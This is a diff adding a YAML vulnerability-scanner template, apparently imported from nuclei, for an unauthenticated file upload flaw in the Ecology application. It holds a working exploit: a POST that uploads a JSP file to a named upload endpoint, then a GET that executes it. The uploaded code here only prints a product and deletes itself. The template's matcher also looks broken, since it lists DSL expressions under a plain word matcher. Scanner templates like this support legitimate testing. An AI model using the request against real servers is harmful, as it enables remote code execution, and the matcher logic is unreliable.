@@ -1,0 +1,53 @@
+id: ecology-arbitrary-file-upload
+name: Ecology - Arbitrary File Upload
+author: ritikchaddha
+severity: critical
+description: Ecology contains an arbitrary file upload vulnerability. An attacker can upload arbitrary files to the server, which in turn can be used to make the application execute file content as code, As a result, an attacker can possibly obtain sensitive information, modify data, and/or execute unauthorized operations.
+tags:
+- ecology
+- fileupload
+- intrusive
+- vuln
+- nuclei
+references:
+- https://mp.weixin.qq.com/s/wH5luLISE_G381W2ssv93g
+info:
+  cwe-id: CWE-434
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  randstr: GVR7mnBhd7hUqZvR
+requests:
+- raw:
+  - 'POST /page/exportImport/uploadOperation.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryFy3iNVBftjP6IOwo
+
+
+    ------WebKitFormBoundaryFy3iNVBftjP6IOwo
+
+    Content-Disposition: form-data; name="file"; filename="GVR7mnBhd7hUqZvR.jsp"
+
+    Content-Type: application/octet-stream
+
+
+    <%out.print(364536*876356);new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+
+    ------WebKitFormBoundaryFy3iNVBftjP6IOwo--'
+  - 'GET /page/exportImport/fileTransfer/GVR7mnBhd7hUqZvR.jsp HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - status_code_1 == 200
+    - contains(body_2, '319463310816') || status_code_2 == 200
